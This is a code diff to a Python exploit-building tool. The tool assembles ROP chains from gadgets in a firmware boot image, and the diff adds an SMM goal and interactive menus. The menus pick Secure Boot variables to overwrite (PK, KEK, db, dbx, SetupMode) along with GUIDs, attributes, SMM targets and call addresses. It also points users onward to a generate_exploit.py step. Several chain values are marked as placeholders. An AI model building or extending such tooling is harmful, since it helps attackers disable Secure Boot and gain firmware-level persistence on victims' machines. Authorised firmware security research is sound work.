@@ -187,6 +187,10 @@ def build_chain(
         payload = b"".join(pack(c) for c in chain) + shellcode
         return payload, "\n".join(explanation)
 
+    elif goal == "smm":
+        explanation.append("Goal: SmmCommunicate-style call (placeholder). Supply the real entry and buffer.")
+        chain = [pop_off, 0x100]  # dummy buffer size stand-in
+
     else:
         explanation.append(f"Unknown goal {goal}; emitting raw gadget address")
         chain = [pop_off]
@@ -198,6 +202,128 @@ def build_chain(
     return payload, "\n".join(explanation)
 
 
+
+# ---------------------------------------------------------------------------
+# Interactive selection helpers
+# ---------------------------------------------------------------------------
+
+COMMON_VARIABLES = [
+    ("PK",           "Platform Key (Secure Boot root)"),
+    ("KEK",          "Key Exchange Key"),
+    ("db",           "Authorized signature database"),
+    ("dbx",          "Forbidden signature database"),
+    ("BootOrder",    "Boot order list"),
+    ("Boot0000",     "First boot entry"),
+    ("SecureBoot",   "Secure Boot enable flag"),
+    ("SetupMode",    "Setup mode flag"),
+    ("Custom",       "Type your own variable name"),
+]
+
+COMMON_GUIDS = [
+    ("8BE4DF61-93CA-11D2-AA0D-00E098032B8C", "EFI Global Variable"),
+    ("D719B2CB-3D3A-4596-A3BC-DAD00E67656F", "EFI Image Security Database"),
+    ("Custom", "Type a GUID"),
+]
+
+COMMON_ATTRS = [
+    (0x00000007, "NV | BS | RT (non-volatile, boot+runtime)"),
+    (0x00000006, "BS | RT"),
+    (0x00000003, "NV | BS"),
+    (0x00000001, "NV only"),
+]
+
+SMM_OPTIONS = [
+    ("SmmCommunicate", "Call SmmCommunicate (needs communicate buffer)"),
+    ("Custom", "Supply your own SMM entry address"),
+]
+
+
+def _prompt_choice(title: str, options: list[tuple], allow_custom_text: bool = False) -> str | int | None:
+    """Print a numbered list and return the chosen value (or None on EOF/empty)."""
+    print(f"\n{title}")
+    for i, item in enumerate(options, 1):
+        label = item[0] if isinstance(item, tuple) else item
+        desc = item[1] if isinstance(item, tuple) and len(item) > 1 else ""
+        extra = f"  – {desc}" if desc else ""
+        print(f"  {i}. {label}{extra}")
+    try:
+        raw = input("Select number (or Enter to skip): ").strip()
+    except EOFError:
+        return None
+    if not raw:
+        return None
+    try:
+        idx = int(raw) - 1
+        if 0 <= idx < len(options):
+            chosen = options[idx]
+            val = chosen[0] if isinstance(chosen, tuple) else chosen
+            if val == "Custom" and allow_custom_text:
+                custom = input("Enter custom value: ").strip()
+                return custom or None
+            return val
+    except ValueError:
+        pass
+    print("Invalid selection")
+    return None
+
+
+def interactive_setvariable() -> dict:
+    """Ask the user which variable to set and collect arguments."""
+    name = _prompt_choice("UEFI variable to set:", COMMON_VARIABLES, allow_custom_text=True)
+    guid = _prompt_choice("Vendor GUID:", COMMON_GUIDS, allow_custom_text=True)
+    attr = _prompt_choice("Attributes:", [(hex(a), d) for a, d in COMMON_ATTRS])
+    try:
+        data = input("Data (hex or ASCII string, Enter for empty): ").strip()
+    except EOFError:
+        data = ""
+    return {
+        "var_name": name or "PK",
+        "guid": guid or COMMON_GUIDS[0][0],
+        "attributes": int(attr, 16) if isinstance(attr, str) and attr.startswith("0x") else 7,
+        "data": data,
+    }
+
+
+def interactive_smm() -> dict:
+    """Ask which SMM path to attempt."""
+    choice = _prompt_choice("SMM target:", SMM_OPTIONS, allow_custom_text=True)
+    try:
+        size = input("Communicate buffer size (decimal, Enter for 0x100): ").strip()
+    except EOFError:
+        size = ""
+    return {
+        "smm_target": choice or "SmmCommunicate",
+        "buffer_size": int(size) if size.isdigit() else 0x100,
+    }
+
+
+def interactive_call(functions: list[tuple[str, int]]) -> int | None:
+    """List discovered functions and let the user pick one by number."""
+    if not functions:
+        print("No interesting functions found in the image.")
+        return None
+    print("\nInteresting functions found:")
+    for i, (name, off) in enumerate(functions, 1):
+        print(f"  {i}. {name}  @ file offset 0x{off:08x}")
+    try:
+        raw = input("Select number to use as call target (Enter to skip): ").strip()
+    except EOFError:
+        return None
+    if not raw:
+        return None
+    try:
+        idx = int(raw) - 1
+        if 0 <= idx < len(functions):
+            name, off = functions[idx]
+            print(f"[!] Using file offset 0x{off:x} of '{name}' as placeholder.")
+            print("    This is NOT the real function address; replace it after you resolve the pointer.")
+            return off
+    except ValueError:
+        pass
+    print("Invalid selection")
+    return None
+
+
 def main() -> int:
     parser = argparse.ArgumentParser(
         description="Build a final ROP payload from gadgets and interesting functions in a boot image"
@@ -206,10 +332,12 @@ def main() -> int:
     parser.add_argument("--arch", default="x86_64", help="Architecture (x86_64, mips, aarch64, …)")
     parser.add_argument(
         "--goal",
-        choices=["setvariable", "call", "write_mem", "shellcode", "list"],
+        choices=["setvariable", "call", "write_mem", "shellcode", "smm", "list"],
         default="list",
         help="What the chain should try to achieve",
     )
+    parser.add_argument("--interactive", action="store_true",
+                        help="Prompt for variable / function / SMM choices")
     parser.add_argument("--call-target", type=lambda x: int(x, 0), default=None,
                         help="Address to call (for --goal call or to override setvariable)")
     parser.add_argument("--write-addr", type=lambda x: int(x, 0), default=None)
@@ -251,6 +379,27 @@ def main() -> int:
     print(f"[+] {len(gadgets)} gadget candidate(s) from Capstone scan")
 
     # 3. Build
+    # Interactive selection (only when requested)
+    extra_info = ""
+    if args.interactive:
+        if args.goal == "setvariable":
+            info = interactive_setvariable()
+            extra_info = (
+                f"Variable: {info['var_name']}\n"
+                f"GUID: {info['guid']}\n"
+                f"Attributes: 0x{info['attributes']:x}\n"
+                f"Data: {info['data']!r}\n"
+            )
+            print(f"[+] Selected variable: {info['var_name']}")
+        elif args.goal == "smm":
+            info = interactive_smm()
+            extra_info = f"SMM target: {info['smm_target']}\nBuffer size: {info['buffer_size']}\n"
+            print(f"[+] Selected SMM target: {info['smm_target']}")
+        elif args.goal == "call":
+            chosen = interactive_call(functions)
+            if chosen is not None and args.call_target is None:
+                args.call_target = chosen
+
     shellcode = args.shellcode.read_bytes() if args.shellcode and args.shellcode.is_file() else b""
     payload, explanation = build_chain(
         args.goal, gadgets, functions, args.arch,
@@ -264,6 +413,7 @@ def main() -> int:
 
     (args.output / "README_ROP_PAYLOAD.txt").write_text(
         f"Goal: {args.goal}\nArchitecture: {args.arch}\nModule: {args.module.name}\n\n"
+        f"{extra_info}"
         f"{explanation}\n\n"
         "Next step:\n"
         "  python3 scripts/generate_exploit.py final_payload.bin --type generic -o ./lab\n"
